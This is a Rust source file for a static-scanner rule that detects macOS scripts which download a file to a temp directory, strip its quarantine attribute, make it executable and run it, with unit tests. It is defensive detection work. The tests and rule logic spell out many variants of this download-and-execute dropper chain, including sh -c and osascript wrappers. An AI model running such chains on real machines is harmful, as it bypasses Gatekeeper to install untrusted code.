@@ -1,0 +1,822 @@
+//! `quarantine-strip-exec` (§5.2, #461): one script downloads a file into a
+//! temp dir, strips its quarantine, makes it executable and runs it. Matched
+//! on the `suspicious-strings` scan, so the file is read once; script text
+//! only, never a binary's scattered strings.
+
+use super::strings::{can_stream, is_documentation, scan_hits};
+use super::{shown_text, Rule, RuleOutcome};
+use crate::context::ScanContext;
+use crate::model::{MatchedSignal, SignalCategory};
+use crate::textclass::starts_with_binary_magic;
+
+/// Weight for a temp-dir target run with no arguments (Notify alone).
+const WEIGHT_NO_ARGS: i32 = 15;
+/// Weight for a temp-dir target run with arguments.
+const WEIGHT_ARGS: i32 = 10;
+
+/// Commands analysed per window, across `sh -c` recursion.
+const MAX_COMMANDS: usize = 50_000;
+/// Bytes of one command considered; the rest is ignored.
+const MAX_COMMAND_BYTES: usize = 16 * 1024;
+/// `sh -c` / `do shell script` nesting followed.
+const MAX_DEPTH: usize = 3;
+/// Each of downloads, strips, chmods and runs tracked per window.
+const MAX_TRACKED: usize = 256;
+/// Wrapper commands (`sudo`, `env`, …) peeled off one command.
+const MAX_PREFIXES: usize = 8;
+
+/// Directory prefixes a legitimate installer's own binary is never run from.
+const TEMP_PREFIXES: [&str; 4] = ["/tmp/", "/private/tmp/", "/var/tmp/", "/Users/Shared/"];
+
+/// The strongest match so far; weight 0 means none.
+#[derive(Clone, Default)]
+pub(super) struct StripHits {
+    weight: i32,
+    target: String,
+}
+
+#[derive(Default)]
+struct Chain {
+    /// Normalised download target, and whether it is in a temp dir.
+    downloads: Vec<(String, bool)>,
+    strips: Vec<String>,
+    chmods: Vec<String>,
+    /// Normalised path run, and whether it got arguments.
+    runs: Vec<(String, bool)>,
+    cwd_temp: bool,
+    commands: usize,
+}
+
+/// Whether `bytes` holds `needle`.
+fn has(bytes: &[u8], needle: &[u8]) -> bool {
+    bytes.windows(needle.len()).any(|w| w == needle)
+}
+
+/// Analyses one window for the chain and keeps the strongest match in `hits`.
+pub(super) fn scan(bytes: &[u8], hits: &mut StripHits) {
+    if !has(bytes, b"xattr") || !(has(bytes, b"curl") || has(bytes, b"wget")) {
+        return;
+    }
+    if let Some((weight, target)) = analyse(&String::from_utf8_lossy(bytes)) {
+        if weight > hits.weight {
+            *hits = StripHits { weight, target };
+        }
+    }
+}
+
+/// Weight and target of the strongest chain in script `text`.
+fn analyse(text: &str) -> Option<(i32, String)> {
+    let mut chain = Chain::default();
+    run_text(text, 0, &mut chain);
+    let mut best: Option<(i32, String)> = None;
+    for (target, in_temp) in &chain.downloads {
+        if !in_temp
+            || !chain.strips.iter().any(|s| same(s, target))
+            || !chain.chmods.iter().any(|c| same(c, target))
+        {
+            continue;
+        }
+        for (_, args) in chain.runs.iter().filter(|(r, _)| same(r, target)) {
+            let w = if *args { WEIGHT_ARGS } else { WEIGHT_NO_ARGS };
+            if best.as_ref().is_none_or(|(b, _)| w > *b) {
+                best = Some((w, target.clone()));
+            }
+        }
+    }
+    best
+}
+
+/// Two normalised paths name one file: equal, or equal basenames.
+fn same(a: &str, b: &str) -> bool {
+    a == b || basename(a) == basename(b)
+}
+
+fn basename(p: &str) -> &str {
+    p.rsplit('/').next().unwrap_or(p)
+}
+
+/// `t` without quotes, `./` and a trailing `/`, `${X}` as `$X`.
+fn norm(t: &str) -> String {
+    let t = t.trim_matches(|c| c == '"' || c == '\'');
+    let mut s = t.replace("${", "$").replace('}', "");
+    while let Some(rest) = s.strip_prefix("./") {
+        s = rest.to_string();
+    }
+    s.trim_end_matches('/').to_string()
+}
+
+/// A normalised path in, or equal to, a temp dir.
+fn in_temp(p: &str) -> bool {
+    TEMP_PREFIXES
+        .iter()
+        .any(|d| p.starts_with(d) || p == d.trim_end_matches('/'))
+        || p.strip_prefix("$TMPDIR")
+            .is_some_and(|rest| rest.is_empty() || rest.starts_with('/'))
+}
+
+fn is_relative(p: &str) -> bool {
+    !p.starts_with(['/', '$', '~'])
+}
+
+/// Logical lines of `text`: `\`-newline joined, `#` comment lines dropped,
+/// split on newline, CR and NUL.
+fn logical_lines(text: &str) -> Vec<String> {
+    let mut out = Vec::new();
+    let mut joined = String::new();
+    for raw in text.split(['\n', '\r', '\0']) {
+        if joined.is_empty() && raw.trim_start().starts_with('#') {
+            continue;
+        }
+        if let Some(head) = raw.strip_suffix('\\') {
+            joined.push_str(head);
+            joined.push(' ');
+            continue;
+        }
+        joined.push_str(raw);
+        if !joined.trim().is_empty() {
+            out.push(std::mem::take(&mut joined));
+        }
+        joined.clear();
+    }
+    if !joined.trim().is_empty() {
+        out.push(joined);
+    }
+    out
+}
+
+/// Splits `line` on `&&`, `||`, `;`, `|` and a lone `&` outside quotes. An
+/// unbalanced quote falls back to splitting everywhere.
+fn split_commands(line: &str) -> Vec<&str> {
+    split_at_operators(line, true)
+        .or_else(|| split_at_operators(line, false))
+        .unwrap_or_default()
+}
+
+/// `None` when `quoted` and a quote is left open.
+fn split_at_operators(line: &str, quoted: bool) -> Option<Vec<&str>> {
+    let b = line.as_bytes();
+    let mut out = Vec::new();
+    let (mut start, mut i) = (0, 0);
+    let mut quote = 0u8;
+    while i < b.len() {
+        let c = b[i];
+        if quote != 0 {
+            if c == b'\\' && quote == b'"' {
+                i += 1;
+            } else if c == quote {
+                quote = 0;
+            }
+        } else if c == b'\\' {
+            i += 1;
+        } else if quoted && (c == b'\'' || c == b'"') {
+            quote = c;
+        } else if matches!(c, b';' | b'|' | b'&') {
+            // `>&`, `<&` and `&>` are redirections, not separators.
+            let redirect = c == b'&'
+                && (i > 0 && matches!(b[i - 1], b'>' | b'<') || b.get(i + 1) == Some(&b'>'));
+            if !redirect {
+                out.push(&line[start..i]);
+                i += usize::from(b.get(i + 1) == Some(&c) && c != b';');
+                start = i + 1;
+            }
+        }
+        i += 1;
+    }
+    if quote != 0 {
+        return None;
+    }
+    out.push(&line[start.min(line.len())..]);
+    Some(out)
+}
+
+/// POSIX-style words of `cmd`; whitespace split with quotes trimmed when a
+/// quote is unbalanced.
+fn tokens(cmd: &str) -> Vec<String> {
+    posix_words(cmd).unwrap_or_else(|| {
+        cmd.split_whitespace()
+            .map(|w| w.trim_matches(|c| c == '"' || c == '\'').to_string())
+            .collect()
+    })
+}
+
+fn posix_words(cmd: &str) -> Option<Vec<String>> {
+    let mut out = Vec::new();
+    let mut cur = String::new();
+    let mut live = false;
+    let mut quote = None;
+    let mut chars = cmd.chars();
+    while let Some(c) = chars.next() {
+        match (quote, c) {
+            (Some(q), _) if c == q => quote = None,
+            (Some('"'), '\\') => match chars.next() {
+                Some(n @ ('"' | '\\' | '$' | '`')) => cur.push(n),
+                Some(n) => {
+                    cur.push('\\');
+                    cur.push(n);
+                }
+                None => cur.push('\\'),
+            },
+            (Some(_), _) => cur.push(c),
+            (None, '\'' | '"') => {
+                quote = Some(c);
+                live = true;
+            }
+            (None, '\\') => {
+                if let Some(n) = chars.next() {
+                    cur.push(n);
+                    live = true;
+                }
+            }
+            (None, c) if c.is_whitespace() => {
+                if live {
+                    out.push(std::mem::take(&mut cur));
+                    live = false;
+                }
+            }
+            (None, c) => {
+                cur.push(c);
+                live = true;
+            }
+        }
+    }
+    if quote.is_some() {
+        return None;
+    }
+    if live {
+        out.push(cur);
+    }
+    Some(out)
+}
+
+fn run_text(text: &str, depth: usize, chain: &mut Chain) {
+    for line in logical_lines(text) {
+        for piece in split_commands(&line) {
+            if chain.commands >= MAX_COMMANDS {
+                return;
+            }
+            chain.commands += 1;
+            run_command(piece, depth, chain);
+        }
+    }
+}
+
+fn truncate(s: &str, max: usize) -> &str {
+    let mut end = s.len().min(max);
+    while !s.is_char_boundary(end) {
+        end -= 1;
+    }
+    &s[..end]
+}
+
+fn is_assignment(t: &str) -> bool {
+    t.split_once('=').is_some_and(|(name, _)| {
+        !name.is_empty() && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+    })
+}
+
+/// A redirection word (`>f`, `2>&1`, `&>f`, `<f`); true in the inner value
+/// when its target is the next word.
+fn redirection(t: &str) -> Option<bool> {
+    let t = t.trim_start_matches(|c: char| c.is_ascii_digit());
+    let t = t.strip_prefix('&').unwrap_or(t);
+    let rest = t.strip_prefix(['>', '<'])?;
+    let rest = rest.trim_start_matches(['>', '<', '|']);
+    Some(rest.is_empty())
+}
+
+/// Whether `rest`, the words after the command word, has a real argument.
+fn has_args(rest: &[String]) -> bool {
+    let mut skip = false;
+    for t in rest {
+        if std::mem::take(&mut skip) || t == "&" {
+            continue;
+        }
+        match redirection(t) {
+            Some(takes_next) => skip = takes_next,
+            None => return true,
+        }
+    }
+    false
+}
+
+const SUDO_ARG_FLAGS: [&str; 8] = ["-u", "-g", "-h", "-p", "-C", "-r", "-t", "-U"];
+
+fn run_command(piece: &str, depth: usize, chain: &mut Chain) {
+    let mut toks = tokens(truncate(piece, MAX_COMMAND_BYTES));
+    if let [d, s, sc, script, ..] = toks.as_slice() {
+        if d == "do" && s == "shell" && sc == "script" {
+            if depth < MAX_DEPTH {
+                run_text(script, depth + 1, chain);
+            }
+            return;
+        }
+    }
+    let mut from = 0;
+    for _ in 0..MAX_PREFIXES {
+        while let Some(t) = toks.get_mut(from) {
+            if matches!(t.as_str(), "then" | "do" | "else" | "if" | "!" | "{" | "(")
+                || is_assignment(t)
+            {
+                from += 1;
+            } else {
+                if let Some(rest) = t.strip_prefix('(') {
+                    *t = rest.to_string();
+                }
+                break;
+            }
+        }
+        let Some(word) = toks.get(from).map(|t| basename(t).to_string()) else {
+            return;
+        };
+        match word.as_str() {
+            "sudo" | "exec" | "nohup" | "command" | "env" | "time" | "nice" | "caffeinate" => {
+                from += 1;
+                while let Some(t) = toks.get(from) {
+                    if !t.starts_with('-') && !(word == "env" && is_assignment(t)) {
+                        break;
+                    }
+                    from += 1 + usize::from(word == "sudo" && SUDO_ARG_FLAGS.contains(&t.as_str()));
+                }
+            }
+            _ => break,
+        }
+    }
+    let Some(first) = toks.get(from) else { return };
+    let word = basename(first).to_string();
+    let args = &toks[from + 1..];
+    match word.as_str() {
+        "sh" | "bash" | "zsh" | "dash" => run_shell(args, depth, chain),
+        "osascript" => {
+            for pair in args.windows(2).filter(|p| p[0] == "-e") {
+                if depth < MAX_DEPTH {
+                    run_text(&pair[1], depth + 1, chain);
+                }
+            }
+        }
+        "cd" => {
+            if let Some(dir) = args.iter().find(|a| !a.starts_with('-')) {
+                let dir = norm(dir);
+                if in_temp(&dir) {
+                    chain.cwd_temp = true;
+                } else if !is_relative(&dir) {
+                    chain.cwd_temp = false;
+                }
+            }
+        }
+        "curl" | "wget" => {
+            for target in download_targets(&word, args) {
+                let target = norm(&target);
+                let temp = in_temp(&target) || (chain.cwd_temp && is_relative(&target));
+                push_capped(&mut chain.downloads, (target, temp));
+            }
+        }
+        "xattr" => {
+            for path in strip_paths(args) {
+                push_capped(&mut chain.strips, norm(&path));
+            }
+        }
+        "chmod" => {
+            for path in chmod_paths(args) {
+                push_capped(&mut chain.chmods, norm(&path));
+            }
+        }
+        _ => {
+            if first.contains('/') || first.starts_with('$') {
+                push_capped(&mut chain.runs, (norm(first), has_args(args)));
+            }
+        }
+    }
+}
+
+fn push_capped<T>(v: &mut Vec<T>, item: T) {
+    if v.len() < MAX_TRACKED {
+        v.push(item);
+    }
+}
+
+/// `sh script args…` runs the script; `sh -c 'text'` is followed.
+fn run_shell(args: &[String], depth: usize, chain: &mut Chain) {
+    for (i, a) in args.iter().enumerate() {
+        let cluster = a.len() > 1 && a.starts_with('-') && !a.starts_with("--");
+        if cluster && a[1..].chars().all(|c| c.is_ascii_alphabetic()) && a.contains('c') {
+            if let (Some(text), true) = (args.get(i + 1), depth < MAX_DEPTH) {
+                run_text(text, depth + 1, chain);
+            }
+            return;
+        }
+        if !a.starts_with('-') {
+            push_capped(&mut chain.runs, (norm(a), has_args(&args[i + 1..])));
+            return;
+        }
+    }
+}
+
+fn is_url(t: &str) -> bool {
+    ["http://", "https://", "ftp://"]
+        .iter()
+        .any(|p| t.starts_with(p))
+}
+
+/// Last path segment of a URL, query and fragment dropped.
+fn url_basename(url: &str) -> Option<String> {
+    let rest = url.split_once("://")?.1;
+    let path = rest.split(['?', '#']).next()?.trim_end_matches('/');
+    let (_, path) = path.split_once('/')?;
+    let name = path.rsplit('/').next()?;
+    (!name.is_empty()).then(|| name.to_string())
+}
+
+fn usable(t: &str) -> bool {
+    !t.is_empty() && t != "-" && t != "/dev/null" && !is_url(t)
+}
+
+/// Files `curl` or `wget` writes: an output option's value, else the URL's
+/// basename for `curl -O` and a bare `wget`.
+fn download_targets(cmd: &str, args: &[String]) -> Vec<String> {
+    let wget = cmd == "wget";
+    let out_flag = if wget { 'O' } else { 'o' };
+    let mut out = Vec::new();
+    let mut url_named = wget;
+    let mut explicit = false;
+    for (i, a) in args.iter().enumerate() {
+        let next = args.get(i + 1).map(String::as_str);
+        if let Some(v) = a
+            .strip_prefix("--output=")
+            .or_else(|| a.strip_prefix("--output-document="))
+        {
+            explicit = true;
+            out.push(v.to_string());
+        } else if a == "--output" || a == "--output-document" {
+            explicit = true;
+            out.extend(next.map(String::from));
+        } else if a.len() > 1 && a.starts_with('-') && !a.starts_with("--") {
+            let letters = &a[1..];
+            if letters.chars().all(|c| c.is_ascii_alphabetic()) {
+                if letters.ends_with(out_flag) {
+                    explicit = true;
+                    out.extend(next.map(String::from));
+                } else if let Some(v) = letters.strip_prefix(out_flag) {
+                    explicit = true;
+                    out.push(v.to_string());
+                } else if !wget && letters.contains('O') {
+                    url_named = true;
+                }
+            } else if let Some(v) = letters.strip_prefix(out_flag) {
+                // `-oFILE` / `-OFILE`.
+                explicit = true;
+                out.push(v.to_string());
+            }
+        }
+    }
+    if url_named && !explicit {
+        out.extend(
+            args.iter()
+                .filter(|a| is_url(a))
+                .filter_map(|u| url_basename(u)),
+        );
+    }
+    out.retain(|t| usable(t));
+    out
+}
+
+/// Paths an `xattr` call strips the quarantine from: `-c`, or `-d` with
+/// `com.apple.quarantine`.
+fn strip_paths(args: &[String]) -> Vec<String> {
+    let mut clear = false;
+    let mut delete = false;
+    let mut words = Vec::new();
+    for a in args {
+        if a.starts_with('-') && a.len() > 1 && !a.starts_with("--") {
+            clear |= a.contains('c');
+            delete |= a.contains('d');
+        } else {
+            words.push(a.clone());
+        }
+    }
+    let quarantine = words.iter().any(|w| w == "com.apple.quarantine");
+    if clear || (delete && quarantine) {
+        words.retain(|w| w != "com.apple.quarantine");
+        words
+    } else {
+        Vec::new()
+    }
+}
+
+/// Whether a `chmod` mode adds an execute bit: `+x`, `u+x`, `a+rx`, or an
+/// octal with an odd digit.
+fn adds_exec(mode: &str) -> bool {
+    if !mode.is_empty() && mode.len() <= 4 && mode.bytes().all(|b| (b'0'..=b'7').contains(&b)) {
+        return mode.bytes().any(|b| (b - b'0') % 2 == 1);
+    }
+    mode.split(',').any(|clause| {
+        let who = clause.trim_start_matches(['u', 'g', 'o', 'a']);
+        who.strip_prefix(['+', '='])
+            .is_some_and(|perm| perm.contains('x'))
+    })
+}
+
+fn chmod_paths(args: &[String]) -> Vec<String> {
+    let mut words = args.iter().filter(|a| !a.starts_with('-'));
+    match words.next() {
+        Some(mode) if adds_exec(mode) => words.cloned().collect(),
+        _ => Vec::new(),
+    }
+}
+
+/// The scanned prefix reads as script text, not a binary.
+fn is_script_text(ctx: &ScanContext) -> bool {
+    let Some(content) = ctx.content.as_deref() else {
+        return false;
+    };
+    let prefix = &content[..content.len().min(512)];
+    if starts_with_binary_magic(prefix) || !ctx.macho().images.is_empty() {
+        return false;
+    }
+    let printable = prefix
+        .iter()
+        .filter(|&&b| matches!(b, b'\n' | b'\t' | b'\r') || (0x20..=0x7e).contains(&b))
+        .count();
+    printable * 100 >= prefix.len() * 85
+}
+
+pub struct QuarantineStripRule;
+
+impl Rule for QuarantineStripRule {
+    fn id(&self) -> &'static str {
+        "quarantine-strip-exec"
+    }
+
+    fn category(&self) -> SignalCategory {
+        SignalCategory::StaticSuspicion
+    }
+
+    /// Fires when one script downloads a file into a temp dir, strips its
+    /// quarantine, makes it executable and runs that path: 15 with no
+    /// arguments, 10 with. Nothing outside a temp dir, nor in a binary or
+    /// documentation.
+    fn evaluate(&self, ctx: &ScanContext) -> Result<Option<MatchedSignal>, RuleOutcome> {
+        let (hits, ok) = scan_hits(ctx).ok_or(RuleOutcome::NotApplicable)?;
+        if !ok {
+            ctx.mark_incomplete(self.id());
+        }
+        let hits = &hits.strip;
+        if hits.weight == 0 || is_documentation(ctx) || !is_script_text(ctx) {
+            return if *ok {
+                Ok(None)
+            } else {
+                Err(RuleOutcome::NotApplicable)
+            };
+        }
+        let run = if hits.weight == WEIGHT_NO_ARGS {
+            "with no arguments"
+        } else {
+            "with arguments"
+        };
+        Ok(Some(MatchedSignal {
+            id: self.id().to_string(),
+            weight: hits.weight,
+            description: format!(
+                "downloads {}, strips its quarantine, makes it executable and runs it from a temp dir {run}",
+                shown_text(&hits.target)
+            ),
+            category: self.category(),
+        }))
+    }
+
+    /// As `suspicious-strings`: the shared scan streams the whole file.
+    fn covers_truncation(&self, ctx: &ScanContext) -> bool {
+        can_stream(ctx) && !ctx.marked_incomplete(self.id())
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn weight(text: &str) -> i32 {
+        analyse(text).map_or(0, |(w, _)| w)
+    }
+
+    const CHAIN: &str =
+        "curl -o /tmp/x https://example.invalid/x && xattr -c /tmp/x && chmod +x /tmp/x && ";
+
+    fn v(s: &[&str]) -> Vec<String> {
+        s.iter().map(|x| x.to_string()).collect()
+    }
+
+    /// No arguments is 15; arguments are 10.
+    #[test]
+    fn tier_by_args() {
+        assert_eq!(weight(&format!("{CHAIN}/tmp/x")), 15);
+        assert_eq!(weight(&format!("{CHAIN}/tmp/x --go")), 10);
+        assert_eq!(weight(&format!("{CHAIN}sudo nohup /tmp/x")), 15);
+        assert_eq!(weight(&format!("{CHAIN}bash /tmp/x")), 15);
+        assert_eq!(weight(&format!("{CHAIN}sh /tmp/x a")), 10);
+    }
+
+    /// Redirections and a trailing `&` are not arguments.
+    #[test]
+    fn redirects_not_args() {
+        for tail in [
+            "/tmp/x >/dev/null",
+            "/tmp/x > /dev/null 2>&1 &",
+            "/tmp/x &>/dev/null &",
+            "/tmp/x 2>/dev/null",
+        ] {
+            assert_eq!(weight(&format!("{CHAIN}{tail}")), 15, "{tail}");
+        }
+    }
+
+    /// Outside a temp dir nothing fires.
+    #[test]
+    fn needs_temp_dir() {
+        let own = "curl -fLo $HOME/.local/bin/t https://example.invalid/t && xattr -c $HOME/.local/bin/t && chmod +x $HOME/.local/bin/t && $HOME/.local/bin/t --version";
+        assert_eq!(weight(own), 0);
+        let cwd = "curl -fLo cs https://example.invalid/cs && xattr -d com.apple.quarantine cs && chmod +x cs && ./cs setup -y";
+        assert_eq!(weight(cwd), 0);
+    }
+
+    /// Every temp-dir spelling counts.
+    #[test]
+    fn temp_spellings() {
+        for dir in [
+            "/tmp/x",
+            "/private/tmp/x",
+            "/var/tmp/x",
+            "$TMPDIR/x",
+            "${TMPDIR}/x",
+            "\"$TMPDIR/x\"",
+            "/Users/Shared/x",
+        ] {
+            let s = format!("curl -o {dir} U && xattr -c {dir} && chmod +x {dir} && {dir}");
+            assert_eq!(weight(&s), 15, "{dir}");
+        }
+        let near = "curl -o /tmpx/x U; xattr -c /tmpx/x; chmod +x /tmpx/x; /tmpx/x";
+        assert_eq!(weight(near), 0);
+        let var = "curl -o $TMPDIRX/x U; xattr -c $TMPDIRX/x; chmod +x $TMPDIRX/x; $TMPDIRX/x";
+        assert_eq!(weight(var), 0);
+    }
+
+    /// A relative target after `cd` into a temp dir is in it.
+    #[test]
+    fn cd_into_temp() {
+        let s = "cd $TMPDIR && curl -o x U && xattr -c x && chmod +x x && ./x";
+        assert_eq!(weight(s), 15);
+        let moved = "cd /tmp\ncd $HOME\ncurl -o x U\nxattr -c x\nchmod +x x\n./x";
+        assert_eq!(weight(moved), 0);
+        let nested = "cd /tmp\ncd sub\ncurl -o x U\nxattr -c x\nchmod 755 x\n./x a";
+        assert_eq!(weight(nested), 10);
+    }
+
+    /// A `sh -c` wrapper is followed, bounded in depth.
+    #[test]
+    fn wrapper_recursion() {
+        let s = "sh -c 'cd $TMPDIR && curl -o x U && xattr -c x && chmod +x x && ./x'";
+        assert_eq!(weight(s), 15);
+        let d = "bash -c \"curl -o /tmp/x U && xattr -c /tmp/x && chmod +x /tmp/x && /tmp/x\"";
+        assert_eq!(weight(d), 15);
+        let osa = "osascript -e 'do shell script \"curl -o /tmp/x U; xattr -c /tmp/x; chmod +x /tmp/x; /tmp/x\"'";
+        assert_eq!(weight(osa), 15);
+        let mut deep = String::from("curl -o /tmp/x U; xattr -c /tmp/x; chmod +x /tmp/x; /tmp/x");
+        for _ in 0..=MAX_DEPTH {
+            deep = format!("sh -c '{}'", deep.replace('\'', "\"").replace('"', "'\\''"));
+        }
+        assert_eq!(weight(&deep), 0);
+    }
+
+    /// AppleScript `do shell script` strings are followed.
+    #[test]
+    fn applescript_string() {
+        let s =
+            "do shell script \"curl -o /tmp/x U && xattr -c /tmp/x && chmod +x /tmp/x && /tmp/x\"";
+        assert_eq!(weight(s), 15);
+    }
+
+    /// `\`-newline continuations join; comment lines are ignored.
+    #[test]
+    fn continuations() {
+        let s = "curl -fsSL \\\n  -o /tmp/x \\\n  U\nxattr -c /tmp/x\nchmod +x /tmp/x\n/tmp/x\n";
+        assert_eq!(weight(s), 15);
+        let c = "# curl -o /tmp/x U\n# xattr -c /tmp/x\n# chmod +x /tmp/x\n# /tmp/x\n";
+        assert_eq!(weight(c), 0);
+    }
+
+    /// Output flag spellings.
+    #[test]
+    fn download_flags() {
+        let t = |cmd: &str, args: &[&str]| download_targets(cmd, &v(args));
+        assert_eq!(t("curl", &["-fsSLo", "f", "U"]), ["f"]);
+        assert_eq!(t("curl", &["-o", "f", "U"]), ["f"]);
+        assert_eq!(t("curl", &["-ofile", "U"]), ["file"]);
+        assert_eq!(t("curl", &["--output", "f", "U"]), ["f"]);
+        assert_eq!(t("curl", &["--output=f", "U"]), ["f"]);
+        assert_eq!(t("wget", &["-qO", "f", "U"]), ["f"]);
+        assert_eq!(t("wget", &["--output-document=f", "U"]), ["f"]);
+        assert!(t("wget", &["-qO-", "U"]).is_empty());
+        assert!(t("curl", &["-o", "/dev/null", "U"]).is_empty());
+    }
+
+    /// `curl -O` and a bare `wget` name the file after the URL path.
+    #[test]
+    fn url_basename_target() {
+        let u = "https://example.invalid/a/b/tool?x=1#f";
+        assert_eq!(download_targets("curl", &v(&["-fsSLO", u])), ["tool"]);
+        assert_eq!(download_targets("wget", &v(&["-q", u])), ["tool"]);
+        assert!(download_targets("wget", &v(&["https://example.invalid"])).is_empty());
+        assert!(download_targets("curl", &v(&[u])).is_empty());
+    }
+
+    /// Strip and chmod spellings.
+    #[test]
+    fn strip_and_chmod() {
+        assert_eq!(strip_paths(&v(&["-c", "f"])), ["f"]);
+        assert_eq!(strip_paths(&v(&["-cr", "f"])), ["f"]);
+        assert_eq!(
+            strip_paths(&v(&["-rd", "com.apple.quarantine", "f"])),
+            ["f"]
+        );
+        assert_eq!(
+            strip_paths(&v(&["-d", "-r", "com.apple.quarantine", "f"])),
+            ["f"]
+        );
+        assert!(strip_paths(&v(&["-d", "other", "f"])).is_empty());
+        assert!(strip_paths(&v(&["-p", "f"])).is_empty());
+        for m in ["+x", "u+x", "a+rx", "755", "711", "0755", "ug=rwx"] {
+            assert!(adds_exec(m), "{m}");
+        }
+        for m in ["-x", "644", "600", "u+rw", "a-x"] {
+            assert!(!adds_exec(m), "{m}");
+        }
+    }
+
+    /// Unbalanced quotes never panic and still split on whitespace.
+    #[test]
+    fn unbalanced_quotes() {
+        let s = "echo \"don't\nsay x\ncurl -o /tmp/x 'U\nxattr -c /tmp/x\nchmod +x /tmp/x\n/tmp/x";
+        assert_eq!(weight(s), 15);
+        assert_eq!(weight("sh -c 'curl -o"), 0);
+        assert_eq!(weight("'''\"\"\" ;;&&|| \\"), 0);
+        assert_eq!(weight(""), 0);
+    }
+
+    /// Basename equality bridges differing spellings of one target.
+    #[test]
+    fn basename_fallback() {
+        let s = "curl -o /tmp/x U && xattr -c x && chmod +x ./x && ./x";
+        assert_eq!(weight(s), 15);
+    }
+
+    /// A missing step, or another path, is not the chain.
+    #[test]
+    fn needs_every_step() {
+        assert_eq!(weight("curl -o /tmp/x U && xattr -c /tmp/x && /tmp/x"), 0);
+        assert_eq!(weight("curl -o /tmp/x U && chmod +x /tmp/x && /tmp/x"), 0);
+        assert_eq!(
+            weight("curl -o /tmp/x U && xattr -c /tmp/x && chmod +x /tmp/x"),
+            0
+        );
+        let other = "curl -o /tmp/x U && xattr -c /tmp/y && chmod +x /tmp/y && /tmp/y";
+        assert_eq!(weight(other), 0);
+        assert_eq!(weight("curl U | sh"), 0);
+    }
+
+    fn eval(name: &str, body: &[u8]) -> Option<MatchedSignal> {
+        let ctx = ScanContext::from_embedded_bytes(name, body.to_vec(), false);
+        QuarantineStripRule.evaluate(&ctx).expect("applicable")
+    }
+
+    /// The rule reports the tier and the target.
+    #[test]
+    fn rule_signal() {
+        let body = format!("#!/bin/sh\n{CHAIN}/tmp/x\n");
+        let sig = eval("x.sh", body.as_bytes()).expect("fires");
+        assert_eq!(sig.id, "quarantine-strip-exec");
+        assert_eq!(sig.weight, 15);
+        assert!(sig.description.contains("/tmp/x"));
+        assert!(sig.description.contains("no arguments"));
+    }
+
+    /// Strings scattered in a binary are not a script.
+    #[test]
+    fn binary_ignored() {
+        let mut body = vec![0u8; 600];
+        body.extend_from_slice(format!("\n{CHAIN}/tmp/x\n").as_bytes());
+        assert!(eval("x.bin", &body).is_none());
+    }
+
+    /// A match in documentation is not run by anything.
+    #[test]
+    fn docs_ignored() {
+        let body = format!("{CHAIN}/tmp/x\n");
+        assert!(eval("README.md", body.as_bytes()).is_none());
+    }
+
+    /// File-controlled target text is escaped in the description.
+    #[test]
+    fn target_escaped() {
+        let t = "'/tmp/a,b;c'";
+        let body = format!("curl -o {t} U && xattr -c {t} && chmod +x {t} && {t}\n");
+        let sig = eval("x.sh", body.as_bytes()).expect("fires");
+        assert!(sig.description.contains("/tmp/a%2Cb%3Bc"));
+    }
+}
